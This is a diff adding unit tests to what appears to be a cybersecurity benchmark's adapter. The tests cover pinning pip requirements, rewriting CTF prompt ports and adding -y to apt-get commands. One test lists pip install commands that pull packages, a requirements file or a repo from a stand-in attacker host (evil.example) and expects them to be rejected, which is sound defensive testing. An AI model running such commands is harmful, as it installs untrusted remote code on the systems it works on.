@@ -251,6 +251,37 @@ def test_env_dockerfile_rejects_unpinned_pip() -> None:
         )
 
 
+def test_pin_requirement_rejects_bypasses() -> None:
+    from cybench.adapter import pin_requirement
+
+    # whitespace variants must not slip through unpinned
+    for bad in (
+        "pip  install requests",
+        "pip\tinstall requests",
+        "pip install --index-url=https://evil.example/simple requests==2.31.0",
+        "pip install --requirement=https://evil.example/req.txt",
+        "pip install https://evil.example/pkg.tar.gz?x==1",
+        "pip install requests>=2.0",
+        "pip install requests~=2.0",
+        "pip install pkg[extra]==1.0",
+        "pip install git+https://evil.example/repo",
+    ):
+        with pytest.raises(ValueError):
+            pin_requirement(bad)
+    # canonical forms still pass
+    assert pin_requirement("pip3 install pwntools") == "pip3 install pwntools==4.12.0"
+    assert "requests==2.31.0" in pin_requirement("pip install requests==2.31.0")
+
+
+def test_rewrite_prompt_ports_fileless() -> None:
+    from cybench.adapter import rewrite_prompt_ports
+
+    prompt = "capture the flag on http://localhost:8901 now"
+    assert "localhost:8901" not in rewrite_prompt_ports(prompt, "cybench-motp")
+    assert "http://localhost:80" in rewrite_prompt_ports(prompt, "cybench-motp")
+    assert rewrite_prompt_ports(prompt, "cybench-permuted") == prompt
+
+
 def test_ensure_apt_yes_inserts_missing_yes() -> None:
     assert ensure_apt_yes("apt-get update && apt-get install unzip") == (
         "apt-get update && apt-get install -y unzip"
@@ -260,6 +291,13 @@ def test_ensure_apt_yes_inserts_missing_yes() -> None:
     assert ensure_apt_yes("apt-get install git -y") == "apt-get install git -y"
     assert ensure_apt_yes("apt update && apt install -y unzip") == (
         "apt update && apt install -y unzip"
+    )
+    # -y before install and combined short flags must not duplicate
+    assert ensure_apt_yes("apt-get -y install foo") == "apt-get -y install foo"
+    assert ensure_apt_yes("apt-get install -yq foo") == "apt-get install -yq foo"
+    # mid-chain sudo is normalized
+    assert ensure_apt_yes("apt-get update && sudo apt-get install foo") == (
+        "apt-get update && apt-get install -y foo"
     )
 
 
